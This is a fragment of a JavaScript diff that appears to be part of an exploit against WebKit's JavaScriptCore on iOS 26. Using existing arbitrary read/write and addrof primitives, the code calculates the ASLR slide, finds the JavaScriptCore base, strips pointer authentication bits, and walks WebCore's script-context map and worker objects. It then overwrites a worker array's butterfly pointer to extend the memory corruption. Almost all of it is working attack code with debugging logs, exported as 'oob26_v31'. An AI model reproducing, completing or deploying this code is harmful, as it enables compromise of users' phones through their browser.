+    log('patch', 'wk_js|' + jsPtr.toString(16));
+    var walk = tryC10PlantedPair(p, jsPtr);
+    if (walk) return walk;
+    return harvestButterfly(p, jsPtr, true);
+  }
+
+  // WebKit: JSWorker is JSDOMWrapper, m_wrapped @ +0x10 (not +0x18).
+  // Worker.m_contextProxy -> WorkerMessagingProxy -> m_workerThread ->
+  // WorkerOrWorkletThread.m_globalScope -> script controller Strong -> JS global.
+  // Pair lives in the worker VM (different malloc arena from main JSWorker).
+  function walkWebKitWorkerToPair(p, jsWorker) {
+    var wrapped = guardedRead64(p, jsWorker + 0x10n);
+    if (!isCppHeapObj(p, wrapped)) {
+      log('patch', 'wk_miss|no_wrapped');
+      return null;
+    }
+    log('patch', 'wk_wrapped|' + wrapped.toString(16));
+    walkReset();
+    var q = [wrapped];
+    var hops = 0;
+    var jsHits = 0;
+    var obj, kids, maxOff, recurse, off, cand, cellPtr, walk, hopIdx;
+    while (q.length && hops < 24) {
+      obj = q.shift();
+      if (!walkMark(obj)) continue;
+      hopIdx = hops;
+      hops++;
+      kids = countIsoKids(p, obj, 0x70);
+      recurse = kids <= 5;
+      maxOff = (!recurse && kids >= 4) ? 0x170 : 0x70;
+      for (off = 0x10; off <= maxOff; off += 8) {
+        cand = guardedRead64(p, obj + BigInt(off));
+        cellPtr = jsValueToCell(cand);
+        if (cellPtr && isMallocHeapPtr(cellPtr)) {
+          jsHits++;
+          walk = harvestWorkerHeapJs(p, cellPtr, jsWorker);
+          if (walk) {
+            log('patch', 'wk_hit|h=' + hops + '|off=' + off.toString(16));
+            return walk;
+          }
+          walk = peekScriptControllerJs(p, cellPtr, jsWorker);
+          if (walk) {
+            log('patch', 'wk_hit|strong|h=' + hops + '|off=' + off.toString(16));
+            return walk;
+          }
+        }
+        if (!isCppHeapObj(p, cand)) continue;
+        walk = peekScriptControllerJs(p, cand, jsWorker);
+        if (walk) {
+          log('patch', 'wk_hit|sc|h=' + hops + '|off=' + off.toString(16));
+          return walk;
+        }
+        if (recurse && hopIdx < 5) q.push(cand);
+      }
+    }
+    log('patch', 'wk_miss|h=' + hops + '|js=' + jsHits);
+    return null;
+  }
+
+  // Walk down from a known-mapped parseFloat page. Do not probe CACHE_LO:
+  // looksMappedPtr(CACHE_LO) is true, but that page is often unmapped (dyld_v1
+  // header, not MH_MAGIC). guardedRead32 cannot catch native SIGSEGV.
+  // 0x2000 pages is the v8.7 proven bound (jsc=skip, process lives).
+  function findMachOBase(p, ptr) {
+    if (!p || typeof ptr !== 'bigint') return 0n;
+    var page = noPACPatch(ptr) & ~0xfffn;
+    var n, magic;
+    for (n = 0; n < 0x2000; n++) {
+      if (!looksCachePtr(page)) break;
+      magic = guardedRead32(p, page);
+      if (magic === 0xfeedfacf || magic === 0xfeedface) return page;
+      page -= 0x1000n;
+    }
+    return 0n;
+  }
+
+  function tryButterflyChainFromScript(p, script) {
+    return tryButterflyFromJSGlobal(p, script);
+  }
+
+  function tryButterflyWalkShallow(p, obj, maxOff) {
+    if (!isMallocHeapPtr(obj)) return null;
+    maxOff = maxOff || 0x38;
+    var off, cand, walk;
+    for (off = 0x10; off <= maxOff; off += 8) {
+      cand = guardedRead64(p, obj + BigInt(off));
+      if (!sameArena(obj, cand)) continue;
+      walk = tryButterflyFromJSGlobal(p, cand);
+      if (walk) return walk;
+    }
+    return null;
+  }
+
+  function tryButterflyWalk(p, obj) {
+    return tryButterflyWalkShallow(p, obj, 0x38);
+  }
+
+  function applyButterflyPatch(p, walk, tag) {
+    if (!walk || typeof p.write64 !== 'function') return false;
+    var want = walk.butterfly;
+    p.write64(walk.unboxed_arr + 8n, want);
+    var got = rawRead64(p, walk.unboxed_arr + 8n);
+    if ((dataPtr(got) || 0n) !== (dataPtr(want) || 0n)) {
+      log('patch', 'butterfly_write_miss|' + tag);
+      return false;
+    }
+    globalThis._ios26_worker_butterfly_patched = true;
+    log('patch', 'butterfly_ok|' + tag);
+    return true;
+  }
+
+  function unslidOffsetTable() {
+    var raw = globalThis.ios26_offsets_unslid || globalThis.ios26_offsets;
+    return normalizeIOS26Offsets(raw);
+  }
+
+  function structOffBig(name, fallback) {
+    var s = globalThis.ios26_structs;
+    if (s && s[name] !== undefined && s[name] !== null) {
+      try { return BigInt(s[name]); } catch (e) {}
+    }
+    var o = unslidOffsetTable();
+    if (o && o[name] !== undefined) return o[name];
+    return BigInt(fallback);
+  }
+
+  function calibrateIOS26SlideSafe(p) {
+    var out = { ok: false, summary: 'nocal' };
+    if (!p || typeof p.addrof !== 'function') {
+      out.summary = 'no_p';
+      return out;
+    }
+    try {
+      var cell = p.addrof(parseFloat);
+      if (!isHeapPtr(cell)) {
+        out.summary = 'pf_cell_bad';
+        return out;
+      }
+      var execOffs = [0x18n, 0x20n];
+      var fnOffs = [0x28n, 0x18n];
+      var pfPtr = 0n;
+      var ei, fi, exec, fn;
+      for (ei = 0; ei < execOffs.length && !pfPtr; ei++) {
+        exec = guardedRead64(p, cell + execOffs[ei]);
+        if (!isMallocHeapPtr(exec)) continue;
+        for (fi = 0; fi < fnOffs.length; fi++) {
+          fn = guardedRead64(p, exec + fnOffs[fi]);
+          if (fn !== null && looksCachePtr(fn)) {
+            pfPtr = noPACPatch(fn);
+            out.exec_off = execOffs[ei].toString(16);
+            out.fn_off = fnOffs[fi].toString(16);
+            break;
+          }
+        }
+      }
+      if (!pfPtr) {
+        out.summary = 'pf_native_miss';
+        log('cal', out.summary);
+        return out;
+      }
+      out.globalFuncParseFloat = pfPtr.toString(16);
+      var jsc = findMachOBase(p, pfPtr);
+      if (jsc) {
+        out.jsc_mach_o = jsc.toString(16);
+        globalThis.ios26_jsc_base = jsc;
+        p.jsc_base = jsc;
+      } else {
+        out.jsc_mach_o = 'skip';
+      }
+      var slide = 0n;
+      var trusted = false;
+      var unslid = unslidOffsetTable();
+      var unslidPf = unslid && unslid.JavaScriptCore__globalFuncParseFloat;
+      var profileTrusted = globalThis.ios26_offsets_trusted === true;
+      if (unslidPf && profileTrusted && (pfPtr & 0xfffn) === (unslidPf & 0xfffn) && looksCachePtr(unslidPf)) {
+        slide = pfPtr - unslidPf;
+        var chk = validateIOS26Slide(slide, p, unslid);
+        if (chk && chk.ok && slide !== 0n) {
+          trusted = true;
+        } else if (chk && chk.ok && slide === 0n) {
+          trusted = true;
+        } else {
+          slide = 0n;
+          out.slide_reject = chk && chk.reason || 'bad_slide';
+        }
+      }
+      p.slide = slide;
+      globalThis.ios26_slide = slide;
+      globalThis.ios26_slide_trusted = trusted;
+      var wcSlide = 0n;
+      if (unslid) {
+        wcSlide = webCoreSlideFromDocument(p, unslid);
+        p.webcore_slide = wcSlide;
+        globalThis.ios26_webcore_slide = wcSlide;
+        if (wcSlide && wcSlide !== slide) {
+          log('cal', 'wc_slide_diff|jsc=' + slide.toString(16) + '|wc=' + wcSlide.toString(16));
+        }
+      }
+      var applySl = trusted ? slide : wcSlide;
+      if (unslid && applySl) {
+        p.offsets = applySlideToOffsets(unslid, applySl);
+        p.offsets_unslid = unslid;
+        globalThis.ios26_offsets_slid = p.offsets;
+        if (!globalThis.ios26_offsets_unslid) globalThis.ios26_offsets_unslid = unslid;
+      } else if (trusted && unslid) {
+        p.offsets = applySlideToOffsets(unslid, slide);
+        p.offsets_unslid = unslid;
+        globalThis.ios26_offsets_slid = p.offsets;
+        if (!globalThis.ios26_offsets_unslid) globalThis.ios26_offsets_unslid = unslid;
+      }
+      out.ok = true;
+      out.slide = slide;
+      out.webcore_slide = wcSlide;
+      out.trusted = trusted;
+      out.summary = 'pf=' + out.globalFuncParseFloat + '|jsc=' + out.jsc_mach_o + '|sl=' + slide.toString(16) + (trusted ? '|dsc' : '|untrusted') + (wcSlide ? '|wc=' + wcSlide.toString(16) : '');
+      log('cal', out.summary);
+      return out;
+    } catch (e) {
+      out.summary = 'err|' + String(e && e.message || e).slice(0, 40);
+      log('cal_err', out.summary);
+      return out;
+    }
+  }
+
+  function dumpObjQwords(p, addr, startOff, endOff, tag) {
+    var parts = [];
+    var off, v;
+    for (off = startOff; off <= endOff; off += 8) {
+      v = guardedRead64(p, addr + BigInt(off));
+      parts.push(off.toString(16) + ':' + (v === null ? 'n' : v.toString(16)));
+    }
+    log('patch', tag + '|' + parts.join(','));
+  }
+
+  function patchIOS26WorkerButterflyFromJS(p, workerJs) {
+    if (!p || typeof p.addrof !== 'function' || !workerJs) {
+      log('patch', 'js_skip|no_worker');
+      return false;
+    }
+    try {
+      log('patch', 'js_walk|begin');
+      var cell = p.addrof(workerJs);
+      if (!isHeapPtr(cell)) {
+        log('patch', 'js_skip|bad_cell');
+        return false;
+      }
+      var bf = guardedRead64(p, cell + 8n);
+      log('patch', 'js_cell|bf=' + hexPtr(bf) + '|cell=' + cell.toString(16));
+      dumpObjQwords(p, cell, 0, 0x18, 'js_inline');
+      log('patch', 'js_walk|wrap10');
+      var wrapHit = 0n;
+      var wrap = guardedRead64(p, cell + 0x10n);
+      if (wrap === null || !isHeapPtr(wrap)) {
+        log('patch', 'js_cand|off=10|w=' + hexPtr(wrap) + '|skip=not_heap');
+      } else {
+        log('patch', 'js_cand|off=10|w=' + wrap.toString(16) + '|vt=' + hexPtr(guardedRead64(p, wrap)));
+        if (isCppHeapObj(p, wrap)) {
+          log('patch', 'js_walk|wrap_ok|10');
+          dumpObjQwords(p, wrap, 0, 0x28, 'js_dump0');
+          dumpObjQwords(p, wrap, 0x30, 0x70, 'js_dump1');
+          wrapHit = wrap;
+        }
+      }
+      var gch = 0n;
+      var child = 0n;
+      if (wrapHit) {
+        child = guardedRead64(p, wrapHit + 0x10n);
+        if (isCppHeapObj(p, child)) {
+          dumpObjQwords(p, child, 0, 0x28, 'js_child0');
+          dumpObjQwords(p, child, 0x30, 0x70, 'js_child1');
+          gch = guardedRead64(p, child + 0x10n);
+          if (isCppHeapObj(p, gch)) {
+            dumpObjQwords(p, gch, 0, 0x28, 'js_gch0');
+          }
+        }
+      }
+      walkReset();
+      log('patch', 'walk_begin');
+      tryMainPairSanity(p);
+      var walk = walkWebKitWorkerToPair(p, cell);
+      if (walk && applyButterflyPatch(p, walk, 'c10pair')) {
+        log('patch', 'js_patch|ok');
+        return true;
+      }
+      log('patch', 'walk_end|' + (walk ? 'js_walk_miss|write' : 'js_walk_miss|no_pair') + '|n=' + _walkCount);
+      return false;
+    } catch (e) {
+      log('patch_err', 'js|' + String(e && e.message || e).slice(0, 40));
+      return false;
+    }
+  }
+
+  var tryPois0nMissLogged = false;
+  var tryPois0nGsLogged = 0;
+
+  function followScriptWrapper(p, script, wrapOff) {
+    script = dataPtr(script);
+    if (!looksLikeCppHeapPtr(script)) return null;
+    // w4 / worker dlopen: Strong is HandleSlot* at script+0x20.
+    // First qword is the slot, second read is the JSGlobalObject JSValue.
+    var slot = dataPtr(rawRead64(p, script + wrapOff));
+    if (!slot || !looksLikeCppHeapPtr(slot)) return null;
+    var inner = jsValueToCell(rawRead64(p, slot));
+    if (inner && looksLikeJSCell(p, inner)) return inner;
+    if (inner && isMallocHeapPtr(inner)) return inner;
+    if (looksLikeJSCell(p, slot)) return slot;
+    if (slot && isMallocHeapPtr(slot)) return slot;
+    return null;
+  }
+
+  function gsFromScriptSlot(p, raw) {
+    var script = dataPtr(raw);
+    if (!script) return null;
+    // 26.1 proven: +0x160 can already be the JSGlobalObject. Prefer the
+    // cell before treating the slot as a C++ WorkerScriptController
+    // (follow +0x20 on a JS cell walks the wrong object).
+    if (looksLikeJSCell(p, script) && !gsLooksHelper(p, script) && !gsLooksGarbage(p, script)) return script;
+    if (looksLikeCppHeapPtr(script)) {
+      var wrap0 = structOffBig('ScriptController_wrapper', 0x20);
+      var offs = [wrap0, 0x20n, 0x18n, 0x10n, 0x28n, 0x30n, 0x8n, 0x38n, 0x40n];
+      var i, gs;
+      for (i = 0; i < offs.length; i++) {
+        gs = followScriptWrapper(p, script, offs[i]);
+        if (gs && !gsLooksGarbage(p, gs) && !gsLooksHelper(p, gs)) return gs;
+      }
+    }
+    return null;
+  }
+
+  function logGsButterfly(p, gs) {
+    var bf = dataPtr(rawRead64(p, gs + 8n));
+    if (!bf || !isMallocHeapPtr(bf)) {
+      log('patch', 'map_gs_bf|' + gs.toString(16) + '|bf=n');
+      return;
+    }
+    var vl = butterflyIndexLen(p, bf);
+    var s0 = rawRead64(p, bf);
+    var s10 = rawRead64(p, bf + 0x10n);
+    var s20 = rawRead64(p, bf + 0x20n);
+    log('patch', 'map_gs_bf|' + gs.toString(16) + '|bf=' + hexPtr(bf) + '|vl=' + vl + '|0=' + hexPtr(s0) + '|10=' + hexPtr(s10) + '|20=' + hexPtr(s20));
+  }
+
+  function eggWalkShallow(p, gs) {
+    if (!gs || !isMallocHeapPtr(gs)) return null;
+    if (gsLooksHelper(p, gs)) return null;
+    var walk = tryC10PlantedPair(p, gs);
+    if (walk) return walk;
+    walk = harvestButterfly(p, gs, true);
+    if (walk) return walk;
+    var bf = dataPtr(rawRead64(p, gs + 8n));
+    if (!bf || !isMallocHeapPtr(bf)) return null;
+    var i, cell, cand, d, bad, v;
+    for (i = 0; i < 12; i++) {
+      cand = rawRead64(p, bf + BigInt(i * 8));
+      if (isHelperMarkJSValue(cand)) continue;
+      cell = jsValueToCell(cand);
+      if (!cell || !isMallocHeapPtr(cell)) continue;
+      walk = tryC10PlantedPair(p, cell);
+      if (walk) return walk;
+      walk = tryPairInSlots(p, cell, 0x28);
+      if (walk) return walk;
+    }
+    bad = 0;
+    for (d = -16; d >= -0x400; d -= 8) {
+      v = rawRead64(p, bf + BigInt(d));
+      if (isHelperMarkJSValue(v)) continue;
+      cell = jsValueToCell(v);
+      if (!cell || !isMallocHeapPtr(cell)) {
+        bad++;
+        if (bad >= 6) break;
+        continue;
+      }
+      bad = 0;
+      walk = tryC10PlantedPair(p, cell);
+      if (walk) return walk;
+      walk = tryPairInSlots(p, cell, 0x28);
+      if (walk) return walk;
+    }
+    return null;
+  }
+
+  function eggWalkFromGS(p, gs) {
+    return eggWalkShallow(p, gs);
+  }
+
+  function tryPois0nContextJs(p, context, deep) {
+    if (!looksMappedPtr(context)) return null;
+    var scriptOffs = [];
+    function pushSO(v) {
+      v = asPatchBig(v);
+      var i;
+      for (i = 0; i < scriptOffs.length; i++) if (scriptOffs[i] === v) return;
+      scriptOffs.push(v);
+    }
+    pushSO(structOffBig('WorkerGlobalScope_script', 0x160));
+    pushSO(0x160n);
+    // 26.0 A18Pro: 150/160/170 are the same junk pointer; older logs found
+    // the real m_script at 0x220 (sc=220). Always try those slots, not only deep.
+    pushSO(0x220n);
+    pushSO(0x200n);
+    pushSO(0x1c0n);
+    pushSO(0x1e0n);
+    pushSO(0x240n);
+    pushSO(0x150n);
+    pushSO(0x170n);
+    pushSO(0x180n);
+    pushSO(0x280n);
+    pushSO(0x210n);
+    pushSO(0x140n);
+    pushSO(0x190n);
+    pushSO(0x1a0n);
+    pushSO(0x100n);
+    if (deep) {
+      var scanOff;
+      for (scanOff = 0x80n; scanOff <= 0x2c0n; scanOff += 8n) pushSO(scanOff);
+    }
+    var junk = dataPtr(guardedRead64(p, context + 0x150n));
+    var j160 = dataPtr(guardedRead64(p, context + 0x160n));
+    var j170 = dataPtr(guardedRead64(p, context + 0x170n));
+    if (!(junk && j160 && j170 && junk === j160 && j160 === j170)) junk = null;
+    var seenGs = {};
+    var bases = [context];
+    var bi, si, script, gs, walk, sk;
+    for (bi = 0; bi < bases.length; bi++) {
+      for (si = 0; si < scriptOffs.length; si++) {
+        script = dataPtr(guardedRead64(p, bases[bi] + scriptOffs[si]));
+        if (!script) continue;
+        if (junk && script === junk) continue;
+        gs = gsFromScriptSlot(p, script);
+        if (!gs) continue;
+        sk = gs.toString(16);
+        if (seenGs[sk]) continue;
+        seenGs[sk] = 1;
+        if (gsLooksGarbage(p, gs)) {
+          if (tryPois0nGsLogged < 8) {
+            tryPois0nGsLogged++;
+            log('patch', 'map_gs_garbage|' + gs.toString(16) + '|sc=' + scriptOffs[si].toString(16));
+          }
+          continue;
+        }
+        if (gsLooksHelper(p, gs)) {
+          if (tryPois0nGsLogged < 8) {
+            tryPois0nGsLogged++;
+            log('patch', 'map_gs_helper|' + gs.toString(16) + '|sc=' + scriptOffs[si].toString(16) + (deep ? '|d' : '|s'));
+            logGsButterfly(p, gs);
+          }
+          continue;
+        }
+        if (tryPois0nGsLogged < 6) {
+          tryPois0nGsLogged++;
+          log('patch', 'map_gs|' + gs.toString(16) + '|sc=' + scriptOffs[si].toString(16) + (deep ? '|d' : '|s'));
+          logGsButterfly(p, gs);
+        }
+        walk = deep ? eggWalkFromGS(p, gs) : eggWalkShallow(p, gs);
+        if (walk) return walk;
+        if (tryPois0nGsLogged <= 6) log('patch', 'map_gs_noegg|' + gs.toString(16));
+      }
+    }
+    if (!tryPois0nMissLogged) {
+      tryPois0nMissLogged = true;
+      log('patch', 'map_script_miss|' + hexPtr(guardedRead64(p, context + 0x150n)) + '|' + hexPtr(guardedRead64(p, context + 0x160n)) + '|' + hexPtr(guardedRead64(p, context + 0x170n)) + '|220=' + hexPtr(guardedRead64(p, context + 0x220n)) + '|200=' + hexPtr(guardedRead64(p, context + 0x200n)) + '|1c0=' + hexPtr(guardedRead64(p, context + 0x1c0n)));
+    }
+    return null;
+  }
+
+  function noPACVtbl(v) {
+    if (v === null || v === undefined) return 0n;
+    return noPACPatch(asPatchBig(v));
+  }
+
+  function pushMapSlide(list, base, sl, tag) {
+    sl = sl === undefined || sl === null ? 0n : asPatchBig(sl);
+    var addr = base + sl;
+    if (!looksCachePtr(addr)) return;
+    var i;
+    for (i = 0; i < list.length; i++) {
+      if (list[i].addr === addr) return;
+    }
+    list.push({ addr: addr, slide: sl, tag: tag });
+  }
+
+  function walkContextsTable(p, mapInfo, wantVtbl, stride, valueOff, usedAddr) {
+    var i;
+    var seen = 0;
+    var keys = 0;
+    var exact = [];
+    var near = [];
+    var loose = [];
+    var poCount = {};
+    for (i = 0n; i < BigInt(mapInfo.len); ++i) {
+      var key = guardedRead64(p, mapInfo.map + stride * i);
+      if (!key) continue;
+      keys++;
+      var raw = guardedRead64(p, mapInfo.map + stride * i + valueOff);
+      var ctx = unwrapMapContext(p, raw);
+      if (!ctx) continue;
+      var vtable = noPACVtbl(guardedRead64(p, ctx));
+      var rec = { ctx: ctx, vt: vtable };
+      if (vtable) {
+        var po = (vtable & 0xfffn).toString(16);
+        poCount[po] = (poCount[po] || 0) + 1;
+      }
+      if (vtableMatchesWant(vtable, wantVtbl)) exact.push(rec);
+      else if (vtableNearWant(vtable, wantVtbl)) near.push(rec);
+      else if (looksLikeWebCoreVtbl(vtable)) loose.push(rec);
+    }
+    function recScore(rec) {
+      var s = 0;
+      if (vtableMatchesWant(rec.vt, wantVtbl)) s += 100;
+      else if (vtableNearWant(rec.vt, wantVtbl)) s += 70;
+      if (wantVtbl && rec.vt && (rec.vt & 0xfffn) === (wantVtbl & 0xfffn)) s += 80;
+      var a150 = dataPtr(guardedRead64(p, rec.ctx + 0x150n));
+      var a160 = dataPtr(guardedRead64(p, rec.ctx + 0x160n));
+      var a170 = dataPtr(guardedRead64(p, rec.ctx + 0x170n));
+      var a220 = dataPtr(guardedRead64(p, rec.ctx + 0x220n));
+      var a200 = dataPtr(guardedRead64(p, rec.ctx + 0x200n));
+      // 26.0 A18Pro: 150===160===170 is junk filler, not a reason to drop the worker.
+      if (a220 && looksLikeCppHeapPtr(a220) && a220 !== a160) s += 32;
+      if (a200 && looksLikeCppHeapPtr(a200) && a200 !== a160 && a200 !== a220) s += 16;
+      if (a160 && looksLikeCppHeapPtr(a160) && a170 && looksLikeCppHeapPtr(a170) && a160 !== a170) s += 24;
+      if (a150 && looksLikeCppHeapPtr(a150) && a150 !== a160) s += 8;
+      if (rec.vt && ((rec.vt & 0xfffn) === 0xec8n || (rec.vt & 0xfffn) === 0x348n || (rec.vt & 0xfffn) === 0x328n)) s += 16;
+      return s;
+    }
+    exact.sort(function (a, b) { return recScore(b) - recScore(a); });
+    var poKeys = [];
+    for (i in poCount) {
+      if (Object.prototype.hasOwnProperty.call(poCount, i)) poKeys.push(i + ':' + poCount[i]);
+    }
+    log('patch', 'map_want|vt=' + hexPtr(wantVtbl) + '|str=' + stride.toString(16) + '|val=' + valueOff.toString(16));
+    log('patch', 'map_walk|str=' + stride.toString(16) + '|val=' + valueOff.toString(16) + '|keys=' + keys + '|ex=' + exact.length + '|nr=' + near.length + '|lo=' + loose.length + '|po=' + poKeys.join(','));
+    function tryList(arr, deep) {
+      var j, walk;
+      for (j = 0; j < arr.length; j++) {
+        seen++;
+        if (seen <= 8) {
+          log('patch', 'map_worker|' + arr[j].ctx.toString(16) + '|vt=' + hexPtr(arr[j].vt) + (vtableMatchesWant(arr[j].vt, wantVtbl) ? '|ex' : (vtableNearWant(arr[j].vt, wantVtbl) ? '|nr' : '|lo')) + '|sc=' + recScore(arr[j]) + (deep ? '|d' : '|s'));
+        }
+        if (j < 4) {
+          log('patch', 'map_dump|' + arr[j].ctx.toString(16) + '|150=' + hexPtr(guardedRead64(p, arr[j].ctx + 0x150n)) + '|160=' + hexPtr(guardedRead64(p, arr[j].ctx + 0x160n)) + '|170=' + hexPtr(guardedRead64(p, arr[j].ctx + 0x170n)) + '|1c0=' + hexPtr(guardedRead64(p, arr[j].ctx + 0x1c0n)) + '|200=' + hexPtr(guardedRead64(p, arr[j].ctx + 0x200n)) + '|220=' + hexPtr(guardedRead64(p, arr[j].ctx + 0x220n)) + '|240=' + hexPtr(guardedRead64(p, arr[j].ctx + 0x240n)));
+        }
+        walk = tryPois0nContextJs(p, arr[j].ctx, deep);
+        if (walk && applyButterflyPatch(p, walk, 'map|' + arr[j].ctx.toString(16) + '|len=' + mapInfo.len)) {
+          log('patch', 'js_patch|ok');
+          return true;
+        }
+      }
+      return false;
+    }
+    if (tryList(exact, false)) return { ok: true, keys: keys, seen: seen };
+    if (tryList(exact, true)) return { ok: true, keys: keys, seen: seen };
+    if (near.length) log('patch', 'map_try_near|n=' + near.length + '|all=' + (exact.length + near.length + loose.length));
+    near.sort(function (a, b) { return recScore(b) - recScore(a); });
+    if (tryList(near, false)) return { ok: true, keys: keys, seen: seen };
+    if (tryList(near, true)) return { ok: true, keys: keys, seen: seen };
+    var likely = [];
+    for (i = 0; i < loose.length; i++) {
+      var po = loose[i].vt ? (loose[i].vt & 0xfffn) : 0n;
+      var s160 = dataPtr(guardedRead64(p, loose[i].ctx + 0x160n));
+      var s170 = dataPtr(guardedRead64(p, loose[i].ctx + 0x170n));
+      var s220 = dataPtr(guardedRead64(p, loose[i].ctx + 0x220n));
+      var wo = wantVtbl ? (wantVtbl & 0xfffn) : 0n;
+      var pd = wo && po ? (po > wo ? po - wo : wo - po) : 0x1000n;
+      if (po === 0xec8n || po === 0x348n || po === 0x328n || pd <= 0x40n) likely.push(loose[i]);
+      else if (s220 && looksLikeCppHeapPtr(s220) && s220 !== s160) likely.push(loose[i]);
+      else if (s160 && s170 && s160 !== s170 && looksLikeCppHeapPtr(s160) && looksLikeCppHeapPtr(s170)) likely.push(loose[i]);
+    }
+    likely.sort(function (a, b) { return recScore(b) - recScore(a); });
+    if (likely.length) log('patch', 'map_try_loose|n=' + likely.length + '|all=' + loose.length);
+    if (tryList(likely, false)) return { ok: true, keys: keys, seen: seen };
+    if (tryList(likely, true)) return { ok: true, keys: keys, seen: seen };
+    return { ok: false, keys: keys, seen: seen, addr: usedAddr };
+  }
+
+  function patchIOS26WorkerButterflyFromMap(p, offsets, slide) {
+    var o = normalizeIOS26Offsets(offsets);
+    if (!o || !o.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts) {
+      log('patch', 'no_offsets');
+      return false;
+    }
+    slide = slide === undefined || slide === null ? 0n : asPatchBig(slide);
+    var wcSlide = 0n;
+    if (p && p.webcore_slide) wcSlide = asPatchBig(p.webcore_slide);
+    else if (globalThis.ios26_webcore_slide) wcSlide = asPatchBig(globalThis.ios26_webcore_slide);
+    if (!wcSlide) {
+      wcSlide = webCoreSlideFromDocument(p, o);
+      if (wcSlide) {
+        if (p) p.webcore_slide = wcSlide;
+        globalThis.ios26_webcore_slide = wcSlide;
+        log('patch', 'wc_slide_lazy|' + wcSlide.toString(16));
+      }
+    }
+    var base = asPatchBig(o.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts);
+    var addrs = [];
+    pushMapSlide(addrs, base, slide, 'jsc');
+    pushMapSlide(addrs, base, wcSlide, 'wc');
+    if (!slide && !wcSlide) pushMapSlide(addrs, base, 0n, 'raw');
+    var mapInfo = null;
+    var used = null;
+    var ai;
+    for (ai = 0; ai < addrs.length; ai++) {
+      log('patch', 'map_try|' + addrs[ai].tag + '|' + addrs[ai].addr.toString(16) + '|sl=' + addrs[ai].slide.toString(16));
+      mapInfo = validateContextsMap(p, addrs[ai].addr);
+      if (mapInfo) {
+        used = addrs[ai];
+        break;
+      }
+    }
+    if (!mapInfo || !used) {
+      log('patch', 'ctx_map_miss|n=' + addrs.length + '|sl=' + slide.toString(16) + '|wc=' + wcSlide.toString(16));
+      return false;
+    }
+    log('patch', 'ctx_map|ok|' + used.addr.toString(16) + '|cap=' + mapInfo.len + '|n=' + mapInfo.keys + '|' + used.tag);
+    tryPois0nMissLogged = false;
+    tryPois0nGsLogged = 0;
+    var wantVtbl = o.WebCore__DedicatedWorkerGlobalScope_vtable ? noPACVtbl(o.WebCore__DedicatedWorkerGlobalScope_vtable) : 0n;
+    if (used.slide && wantVtbl) wantVtbl = noPACVtbl(wantVtbl + used.slide);
+    var stride0 = structOffBig('ContextsMap_stride', 0x30);
+    var value0 = structOffBig('ContextsMap_value', 0x20);
+    var strides = [];
+    var values = [];
+    function pushOff(list, v) {
+      v = asPatchBig(v);
+      var i;
+      for (i = 0; i < list.length; i++) if (list[i] === v) return;
+      list.push(v);
+    }
+    pushOff(strides, stride0);
+    pushOff(strides, 0x30n);
+    pushOff(strides, 0x28n);
+    pushOff(strides, 0x20n);
+    pushOff(values, value0);
+    pushOff(values, 0x20n);
+    pushOff(values, 0x18n);
+    pushOff(values, 0x28n);
+    var si, vi, result, last = { keys: 0, seen: 0 };
+    for (si = 0; si < strides.length; si++) {
+      for (vi = 0; vi < values.length; vi++) {
+        if (values[vi] >= strides[si]) continue;
+        result = walkContextsTable(p, mapInfo, wantVtbl, strides[si], values[vi], used.addr);
+        if (result.ok) return true;
+        if (result.seen > last.seen) last = result;
+        else last = { keys: last.keys || result.keys, seen: last.seen, addr: result.addr };
+      }
+    }
+    log('patch', 'worker_not_found|cap=' + mapInfo.len + '|hit=' + last.seen + '|keys=' + last.keys + '|ctx=' + used.addr.toString(16));
+    return false;
+  }
+
+  function patchIOS26WorkerButterfly(p, offsets, opts) {
+    opts = opts || {};
+    if (!p || typeof p.read64 !== 'function' || typeof p.write64 !== 'function') return false;
+    try {
+      var allowMap = opts.allowProfileMap === true && opts.heapOnly !== true &&
+        (globalThis.ios26_slide_trusted === true || !!(globalThis.ios26_webcore_slide));
+      if (allowMap) {
+        var unslid = globalThis.ios26_offsets_unslid || globalThis.ios26_offsets || offsets;
+        var slide = 0n;
+        if (p && p.slide !== undefined && p.slide !== null) slide = asPatchBig(p.slide);
+        else if (globalThis.ios26_slide !== undefined && globalThis.ios26_slide !== null) slide = asPatchBig(globalThis.ios26_slide);
+        if (!slide && globalThis.ios26_webcore_slide) slide = asPatchBig(globalThis.ios26_webcore_slide);
+        if (patchIOS26WorkerButterflyFromMap(p, unslid, slide)) return true;
+        log('patch', 'map_miss');
+        return false;
+      }
+      log('patch', opts.heapOnly ? 'heap_only_miss' : 'profile_map_skip');
+      return false;
+    } catch (e) {
+      log('patch_err', (e.message || '').slice(0, 60));
+      return false;
+    }
+  }
+
+  if (typeof globalThis !== 'undefined') {
+    globalThis.establishIOS26MainPrimitives = establishIOS26MainPrimitives;
+    globalThis.patchIOS26WorkerButterfly = patchIOS26WorkerButterfly;
+    globalThis.patchIOS26WorkerButterflyFromJS = patchIOS26WorkerButterflyFromJS;
+    globalThis.calibrateIOS26SlideSafe = calibrateIOS26SlideSafe;
+    globalThis.guardedRead64 = guardedRead64;
+    globalThis.verifyIOS26Addrof = verifyAddrof;
+    globalThis.applySlideToIOS26Offsets = applySlideToOffsets;
+    globalThis.normalizeIOS26Offsets = normalizeIOS26Offsets;
+    globalThis.kickIOS26OverlapImmediate = function (versionStr, chip) {
+      versionStr = versionStr || '26.0';
+      chip = chip || globalThis._ios26_chip || 'A17Pro';
+      log('kick', versionStr + '|' + chip);
+      return establishIOS26MainPrimitives(versionStr, chip, 0);
+    };
+    globalThis.validateIOS26Slide = validateIOS26Slide;
+    globalThis.IOS26_OVERLAP_REV = 'oob26_v31';
+    log('deploy', 'oob26_v31');
+  }
+})();
